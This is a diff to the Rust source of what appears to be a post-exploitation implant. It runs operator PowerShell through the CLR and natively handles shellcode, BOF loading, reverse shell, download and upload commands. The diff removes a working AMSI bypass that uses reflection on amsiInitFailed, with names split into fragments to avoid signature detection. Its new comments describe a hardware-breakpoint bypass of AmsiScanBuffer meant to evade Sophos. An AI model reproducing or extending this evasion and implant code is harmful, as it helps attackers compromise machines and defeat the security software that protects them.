@@ -6,10 +6,10 @@
 // ETW, and NTDLL patches applied by the evasion component remain
 // effective for every command.
 //
-// AMSI is disabled via CLR reflection before each PS command:
-//   amsiInitFailed = true  (System.Management.Automation.AmsiUtils)
-// This never touches amsi.dll function bytes — avoids Sophos
-// AmsiRegistrationProtection.
+// AMSI is handled at the native level by the amsi_hwbp evasion component
+// which sets a hardware breakpoint on AmsiScanBuffer via DR1 + VEH.
+// No memory patching, no PS-layer bypass — invisible to Sophos
+// AmsiRegistrationProtection and AMSI itself can't scan the bypass.
 //
 // Non-PS control commands (BOF, shellcode, download, revshell, upload,
 // !info) are handled natively before falling through to ps_exec so
@@ -22,7 +22,6 @@ use rustclr::PowerShell;
 use std::ffi::c_void;
 use std::io::{Read, Write};
 use std::os::windows::process::CommandExt;
-use std::process::Command;
 use std::sync::atomic::{AtomicU32, Ordering};
 use windows::core::{PCSTR, PCWSTR};
 use windows::Win32::System::LibraryLoader::{GetModuleHandleA, GetProcAddress};
@@ -89,19 +88,9 @@ fn ps_exec(cmd: &str) -> String {
         Err(e) => return format!("clr init error: {e}"),
     };
 
-    // Disable AMSI via CLR reflection before executing the operator command.
-    // Sets System.Management.Automation.AmsiUtils.amsiInitFailed = true.
-    // This never touches amsi.dll function bytes — avoids AmsiRegistrationProtection.
-    // The type and field names are built from fragments so they don't appear as
-    // complete strings in the binary.
-    let ns   = ["System.Management.", "Automation."];
-    let cls  = ["Amsi", "Utils"];
-    let fld  = ["amsiInit", "Failed"];
-    let bypass = format!(
-        "$t=[Ref].Assembly.GetType('{}{}{}{}');$f=$t.GetField('{}{}','NonPublic,Static');$f.SetValue($null,$true)",
-        ns[0], ns[1], cls[0], cls[1], fld[0], fld[1]
-    );
-    let _ = ps.execute(&bypass);
+    // AMSI is handled at the native level by the amsi_hwbp evasion component
+    // (hardware breakpoint on AmsiScanBuffer — no memory patching, no PS-layer
+    // bypass that AMSI could scan and flag).
 
     match ps.execute(cmd) {
         Ok(out) => if out.trim().is_empty() { "OK".to_string() } else { out },
@@ -415,8 +404,8 @@ fn handle_bof_inline(arg: &str) -> String {
             }
         };
 
-        WaitForSingleObject(thread, 60_000);
-        CloseHandle(thread).ok();
+        let _ = WaitForSingleObject(thread, 60_000);
+        let _: Result<(), _> = CloseHandle(thread);
 
         let hdr         = mem as *const u8;
         let output_ptr  = u64::from_le_bytes(*(hdr.add(24) as *const [u8; 8])) as *const u8;
